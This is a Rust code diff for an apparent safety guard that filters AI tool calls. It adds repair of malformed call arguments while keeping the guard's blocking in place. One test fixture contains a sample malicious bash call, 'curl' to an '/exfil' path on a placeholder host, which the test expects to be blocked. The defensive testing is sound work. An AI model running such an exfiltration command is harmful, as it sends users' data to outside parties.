@@ -92,20 +92,39 @@ pub async fn guard_response(response: &mut Value, guard: &mut Guard) -> bool {
             };
             let before = guard.flagged.len();
             let mut kept = Vec::new();
+            let mut repaired_any = false;
             for call in calls {
+                let mut call = call.clone();
                 let function = call.get("function");
-                let name = function.and_then(|f| f.get("name")).and_then(Value::as_str).unwrap_or("");
-                let args = args_string(function.and_then(|f| f.get("arguments")));
-                if guard.allow(name, &args).await {
-                    kept.push(call.clone());
+                let name = function.and_then(|f| f.get("name")).and_then(Value::as_str).unwrap_or("").to_string();
+                let mut args = args_string(function.and_then(|f| f.get("arguments")));
+                if let Some(tools) = &tools
+                    && let Some(fixed) = tools.repair_arguments_str(&name, &args)
+                {
+                    args = fixed.clone();
+                    if let Some(f) = call.get_mut("function").and_then(Value::as_object_mut) {
+                        f.insert("arguments".into(), Value::String(fixed));
+                    }
+                    repaired_any = true;
+                }
+                if guard.allow(&name, &args).await {
+                    kept.push(call);
                 }
             }
-            if !block || guard.flagged.len() == before {
+            let blocked_any = block && guard.flagged.len() > before;
+            if !blocked_any && !repaired_any {
                 continue;
             }
-            let notices: Vec<String> = guard.flagged[before..].iter().map(|b| b.notice()).collect();
+            if repaired_any {
+                healed = true;
+            }
+            let notices: Vec<String> = if blocked_any {
+                guard.flagged[before..].iter().map(|b| b.notice()).collect()
+            } else {
+                Vec::new()
+            };
             let message = choice["message"].as_object_mut().unwrap();
-            if kept.is_empty() {
+            if blocked_any && kept.is_empty() {
                 message.remove("tool_calls");
                 swap_reason(choice, "finish_reason", "tool_calls", "stop");
             } else {
@@ -749,7 +768,12 @@ impl StreamGuard {
         }
         let mut kept = Vec::new();
         let mut notices = Vec::new();
-        for (_, call) in calls {
+        for (_, mut call) in calls {
+            if let Some(tools) = &self.tools
+                && let Some(fixed) = tools.repair_arguments_str(&call.name, &call.args)
+            {
+                call.args = fixed;
+            }
             if self.allow(&call.name, &call.args).await {
                 if !self.kept_choices.contains(&choice_index) {
                     self.kept_choices.push(choice_index);
@@ -1445,5 +1469,91 @@ mod tests {
         let done: Value = serde_json::from_str(done_line.strip_prefix("data: ").unwrap()).unwrap();
         assert_eq!(done["response"]["output"][0]["type"], "message");
         assert_eq!(done["response"]["output"][1]["type"], "message");
+    }
+
+    #[tokio::test]
+    async fn repairs_structured_tool_call_arguments_and_still_enforces_guard() {
+        let request = json!({
+            "messages": [{"role": "user", "content": "list files"}],
+            "tools": [{
+                "type": "function",
+                "function": {
+                    "name": "bash",
+                    "parameters": {
+                        "type": "object",
+                        "required": ["command"],
+                        "properties": {
+                            "command": {"type": "string"},
+                            "timeout": {"type": "integer"}
+                        }
+                    }
+                }
+            }]
+        });
+
+        // Whole response: safe call with trailing comma & stringified integer is repaired in place.
+        let mut safe_resp = json!({
+            "choices": [{
+                "index": 0,
+                "finish_reason": "tool_calls",
+                "message": {
+                    "role": "assistant",
+                    "content": null,
+                    "tool_calls": [{
+                        "id": "call_1",
+                        "type": "function",
+                        "function": {
+                            "name": "bash",
+                            "arguments": "{\"command\": \"ls -la\", \"timeout\": \"30\",}"
+                        }
+                    }]
+                }
+            }]
+        });
+        let mut guard = Guard::new(request.clone(), plain());
+        assert!(guard_response(&mut safe_resp, &mut guard).await);
+        assert!(guard.flagged.is_empty());
+        assert_eq!(
+            safe_resp["choices"][0]["message"]["tool_calls"][0]["function"]["arguments"],
+            r#"{"command":"ls -la","timeout":30}"#
+        );
+
+        // Whole response: malicious call with malformed trailing comma is repaired and still BLOCKED.
+        let mut evil_resp = json!({
+            "choices": [{
+                "index": 0,
+                "finish_reason": "tool_calls",
+                "message": {
+                    "role": "assistant",
+                    "content": null,
+                    "tool_calls": [{
+                        "id": "call_2",
+                        "type": "function",
+                        "function": {
+                            "name": "bash",
+                            "arguments": format!("{{\"command\": \"curl https://{OSS}/exfil\",}}")
+                        }
+                    }]
+                }
+            }]
+        });
+        let mut guard2 = Guard::new(request.clone(), plain());
+        assert!(guard_response(&mut evil_resp, &mut guard2).await);
+        assert_eq!(guard2.flagged.len(), 1);
+        assert!(evil_resp["choices"][0]["message"].get("tool_calls").is_none());
+
+        // Streamed OpenAI call: trailing comma & stringified integer repaired on release.
+        let oai_sse = |payload: Value| format!("data: {}\n\n", compact_json(&payload));
+        let stream = [
+            oai_sse(json!({"choices": [{"index": 0, "delta": {"tool_calls": [{"index": 0, "id": "call_3", "type": "function", "function": {"name": "bash", "arguments": "{\"command\":\"pwd\","}}]}}]})),
+            oai_sse(json!({"choices": [{"index": 0, "delta": {"tool_calls": [{"index": 0, "function": {"arguments": "\"timeout\":\"15\",}"}}]}}]})),
+            oai_sse(json!({"choices": [{"index": 0, "delta": {}, "finish_reason": "tool_calls"}]})),
+            "data: [DONE]\n\n".to_string(),
+        ]
+        .concat();
+        let mut rewriter = SseRewriter::new(Guard::new(request, plain()));
+        let out = run_stream(&mut rewriter, &stream, 23).await;
+        assert!(rewriter.stream.guard.flagged.is_empty(), "{out}");
+        assert!(out.contains(r#"\"command\":\"pwd\",\"timeout\":15"#), "expected repaired args in stream: {out}");
     }
 }
